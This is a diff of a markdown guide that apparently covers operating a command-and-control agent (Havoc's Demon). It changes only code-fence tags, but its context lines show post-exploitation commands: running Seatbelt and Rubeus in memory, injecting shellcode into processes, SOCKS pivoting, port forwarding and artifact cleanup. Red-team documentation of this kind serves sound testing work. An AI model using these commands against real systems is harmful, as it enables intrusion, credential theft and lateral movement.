@@ -212,7 +212,7 @@ When a Demon checks in it appears in the session table. Right-click →
 **Interact** (or double-click) to open the console. Core post-exploitation
 commands:
 
-```
+```text
 # Situational awareness
 whoami
 pwd
@@ -235,7 +235,7 @@ upload /opt/tools/tool.exe C:\Windows\Temp\tool.exe
 The Demon supports in-memory execution of .NET assemblies and Beacon Object
 Files, avoiding disk writes:
 
-```
+```text
 # Execute a .NET assembly in-memory (e.g., Seatbelt, Rubeus)
 dotnet inline-execute /opt/tools/Seatbelt.exe -group=system
 
@@ -245,7 +245,7 @@ inline-execute /opt/bofs/whoami.o
 
 ### Step 8: Process injection and migration
 
-```
+```text
 # Inject shellcode into a spawned/target process
 shellcode inject x64 PID /tmp/payload.bin
 
@@ -255,7 +255,7 @@ proc create C:\Windows\System32\notepad.exe
 
 ### Step 9: Pivot into segmented networks
 
-```
+```text
 # Start a SOCKS5 proxy through the Demon for proxychains tooling
 socks add 1080
 
@@ -265,7 +265,7 @@ rportfwd add 8443 10.0.5.20 443
 
 ### Step 10: Clean up
 
-```
+```text
 # Remove uploaded artifacts and exit the agent cleanly
 rm C:\Windows\Temp\tool.exe
 exit
